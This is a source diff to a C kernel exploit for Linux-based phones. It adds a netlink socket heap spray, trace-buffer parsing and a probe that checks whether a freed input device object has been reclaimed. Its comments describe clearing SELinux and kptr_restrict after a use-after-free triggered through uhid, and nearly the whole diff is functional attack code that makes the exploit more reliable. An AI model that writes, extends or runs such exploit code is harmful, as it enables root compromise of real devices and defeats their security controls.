@@ -17,6 +17,7 @@
 #include <errno.h>
 #include <fcntl.h>
 #include <linux/input.h>
+#include <linux/netlink.h>
 #include <linux/uhid.h>
 #include <sched.h>
 #include <signal.h>
@@ -271,6 +272,126 @@ static const unsigned char rdesc_pad[] = {
 
 static int spray_fd[SPRAY_PAIRS][2];
 
+/* Unix skb heads are allocated GFP_KERNEL_ACCOUNT, so they come from
+ * kmalloc-cg-* when memcg kmem is enabled. input_allocate_device() is
+ * plain GFP_KERNEL (kmalloc-2k). Netlink USERSOCK alloc_skb() is also
+ * GFP_KERNEL, and a 1664-byte head still rounds to kmalloc-2k with the
+ * payload at offset 0. Only phones with more than 8 cpus use it; the
+ * 8-core spray stays the unix even-split. */
+#define NL_SPRAY_FDS 32
+
+static int nl_fd[NL_SPRAY_FDS];
+static struct sockaddr_nl nl_dst[NL_SPRAY_FDS];
+static int nl_ready;
+static int nl_cursor;
+static int nl_warned;
+static int nl_rcvbuf;
+
+static void nl_close_all(void)
+{
+    for (int i = 0; i < NL_SPRAY_FDS; i++) {
+        if (nl_fd[i] >= 0)
+            close(nl_fd[i]);
+        nl_fd[i] = -1;
+    }
+    nl_ready = 0;
+}
+
+static int nl_setup(void)
+{
+    int bufsz = 8 << 20;
+
+    nl_close_all();
+    for (int i = 0; i < NL_SPRAY_FDS; i++) {
+        struct sockaddr_nl addr;
+        socklen_t alen = sizeof(addr);
+        int fd = socket(AF_NETLINK, SOCK_DGRAM | SOCK_CLOEXEC, NETLINK_USERSOCK);
+        int got = 0;
+        socklen_t glen = sizeof(got);
+
+        if (fd < 0)
+            goto fail;
+        setsockopt(fd, SOL_SOCKET, SO_RCVBUF, &bufsz, sizeof(bufsz));
+        setsockopt(fd, SOL_SOCKET, SO_SNDBUF, &bufsz, sizeof(bufsz));
+        memset(&addr, 0, sizeof(addr));
+        addr.nl_family = AF_NETLINK;
+        if (bind(fd, (struct sockaddr *)&addr, sizeof(addr)) != 0) {
+            close(fd);
+            goto fail;
+        }
+        memset(&addr, 0, sizeof(addr));
+        if (getsockname(fd, (struct sockaddr *)&addr, &alen) != 0 ||
+            addr.nl_pid == 0) {
+            close(fd);
+            goto fail;
+        }
+        if (i == 0 &&
+            getsockopt(fd, SOL_SOCKET, SO_RCVBUF, &got, &glen) == 0)
+            nl_rcvbuf = got;
+        nl_fd[i] = fd;
+        nl_dst[i] = addr;
+    }
+    nl_ready = 1;
+    nl_cursor = 0;
+    nl_warned = 0;
+    return 0;
+fail:
+    nl_close_all();
+    return -1;
+}
+
+static void nl_drain(void)
+{
+    static unsigned char tmp[65536];
+
+    if (!nl_ready)
+        return;
+    for (int i = 0; i < NL_SPRAY_FDS; i++) {
+        if (nl_fd[i] < 0)
+            continue;
+        for (;;) {
+            ssize_t n = recv(nl_fd[i], tmp, sizeof(tmp), MSG_DONTWAIT);
+
+            if (n <= 0)
+                break;
+        }
+    }
+}
+
+static int nl_send_one(const unsigned char *buf)
+{
+    int i = nl_cursor++ % NL_SPRAY_FDS;
+    ssize_t n = sendto(nl_fd[i], buf, SPRAY_LEN, MSG_DONTWAIT | MSG_NOSIGNAL,
+                       (struct sockaddr *)&nl_dst[i], sizeof(nl_dst[i]));
+
+    return n == (ssize_t)SPRAY_LEN ? 0 : -1;
+}
+
+/* Best-effort. A short send must not abort the unix spray. */
+static void nl_fire(int cpu, long count, const unsigned char *buf)
+{
+    cpu_set_t one;
+    long sent = 0;
+
+    if (!nl_ready || count <= 0)
+        return;
+    CPU_ZERO(&one);
+    CPU_SET(cpu, &one);
+    if (sched_setaffinity(0, sizeof(one), &one) != 0)
+        return;
+    for (long k = 0; k < count; k++) {
+        if (nl_send_one(buf) != 0) {
+            if (!nl_warned) {
+                printf("[ch] netlink spray short sent=%ld want=%ld errno=%d\n",
+                       sent, count, errno);
+                nl_warned = 1;
+            }
+            return;
+        }
+        sent++;
+    }
+}
+
 static int spray_setup(void)
 {
     int rcv = 1048576;
@@ -303,6 +424,7 @@ static void spray_drain(void)
                 break;
         }
     }
+    nl_drain();
 }
 
 static int spray_on_cpu(int cpu, long count, long *done, const unsigned char *buf)
@@ -349,6 +471,9 @@ static int spray_fire(long n, const unsigned char *buf)
     if (ncpu == 1 && g_nonline > ncpu) {
         long share = n / 8;
 
+        /* GFP_KERNEL kmalloc-2k first, while this CPU's freelist still
+         * has the input_dev. Unix stays as the accounted-cache path. */
+        nl_fire(ids[0], n, buf);
         if (spray_on_cpu(ids[0], n, &done, buf) != 0) {
             sched_setaffinity(0, sizeof(saved), &saved);
             return -1;
@@ -520,6 +645,48 @@ static void trace_scan(const unsigned char *raw, long n, rec_fn fn, void *ctx)
     }
 }
 
+/* trace_scan() drops kfree records (they are shorter than 32 bytes). */
+static void trace_scan_min(const unsigned char *raw, long n, size_t min_total,
+                           rec_fn fn, void *ctx)
+{
+    for (long base = 0; base + (long)PAGE <= n; base += PAGE) {
+        unsigned long long commit = u64(raw, base + 8);
+        size_t o = base + 16, end = base + 16 + commit;
+
+        if (end > (size_t)base + PAGE)
+            end = (size_t)base + PAGE;
+        while (o + 4 <= end) {
+            unsigned hdr = u32(raw, o), tl = hdr & 31, td = hdr >> 5;
+            size_t total;
+            int data = 0;
+
+            if (tl == 29) {
+                if (!td)
+                    break;
+                total = 4 + u32(raw, o + 4);
+            } else if (tl == 30 || tl == 31) {
+                total = 8;
+            } else if (tl == 0) {
+                total = 4 + u32(raw, o + 4);
+                data = 1;
+            } else {
+                total = 4 + tl * 4;
+                data = 1;
+            }
+            if (data && total >= min_total) {
+                size_t p = o + (tl == 0 ? 8 : 4);
+                size_t need = total >= 40 ? 40 : min_total;
+
+                if (p + need <= end)
+                    fn(raw + p, total, ctx);
+            }
+            if (total < 4)
+                break;
+            o += total;
+        }
+    }
+}
+
 struct slide_ctx {
     unsigned long long site;
     int hits;
@@ -599,6 +766,36 @@ static int g_dumpcred;
 static unsigned long long g_ftA;
 static unsigned long long g_ftCand[4];
 static int g_ftN;
+
+struct reclaim_probe {
+    int freed;
+    int hit;
+    unsigned long long req;
+    unsigned long long alloc;
+    unsigned long long site;
+    int kmalloc_recs;
+    int kfree_recs;
+};
+
+static void reclaim_probe_cb(const unsigned char *p, size_t total, void *ctx)
+{
+    struct reclaim_probe *c = ctx;
+    unsigned long long ptr = u64(p, 16);
+
+    if (total >= 40) {
+        c->kmalloc_recs++;
+        if (g_ftA && ptr == g_ftA) {
+            c->hit++;
+            c->req = u64(p, 24);
+            c->alloc = u64(p, 32);
+            c->site = u64(p, 8);
+        }
+    } else {
+        c->kfree_recs++;
+        if (g_ftA && ptr == g_ftA)
+            c->freed++;
+    }
+}
 
 static void cred_cb(const unsigned char *p, size_t total, void *ctx)
 {
@@ -1142,6 +1339,11 @@ static int exploit_main(int argc, char **argv)
     if (spray_setup() != 0)
         return 1;
     cpus_ensure();
+    if (g_nonline > 8 && nl_setup() != 0)
+        printf("[ch] netlink spray unavailable errno=%d\n", errno);
+    else if (g_nonline > 8)
+        printf("[ch] netlink spray ready fds=%d rcvbuf=%d\n",
+               NL_SPRAY_FDS, nl_rcvbuf);
     buf = malloc(SPRAY_LEN);
     if (!buf)
         return 1;
@@ -1244,6 +1446,10 @@ static int exploit_main(int argc, char **argv)
      * store.  The fake is primed so the following pad report lands in the
      * freed input_dev slot; SELinux and kptr_restrict are cleared next. */
     printf("[ch] pre-window: destroy + control store\n");
+    if (nl_ready) {
+        trace_clear();
+        wr(TR "/tracing_on", "1");
+    }
     uhid_destroy(ft);
     close(ft);
     ft = -1;
@@ -1260,6 +1466,25 @@ static int exploit_main(int argc, char **argv)
                 hit = 1;
             printf("[ch] pre ctl round %d -> %d\n", r,
                    read_int_file("/proc/sys/kernel/perf_event_paranoid"));
+            if (r == 0 && nl_ready) {
+                struct reclaim_probe rp;
+                unsigned char *rawk = malloc(BUF_BYTES);
+
+                wr(TR "/tracing_on", "0");
+                memset(&rp, 0, sizeof(rp));
+                if (rawk) {
+                    for (int ck = 0; ck < g_nonline; ck++) {
+                        long nk = read_cpu(g_oncpu[ck], rawk, BUF_BYTES);
+
+                        if (nk > 0)
+                            trace_scan_min(rawk, nk, 24, reclaim_probe_cb, &rp);
+                    }
+                    free(rawk);
+                }
+                printf("[ch] reclaim touch_kfree=%d touch_reuse=%d req=%llu alloc=%llu site=%#llx recs=%d/%d\n",
+                       rp.freed, rp.hit, rp.req, rp.alloc, rp.site,
+                       rp.kfree_recs, rp.kmalloc_recs);
+            }
         }
         if (!hit) {
             puts("[ch] pre control store failed");
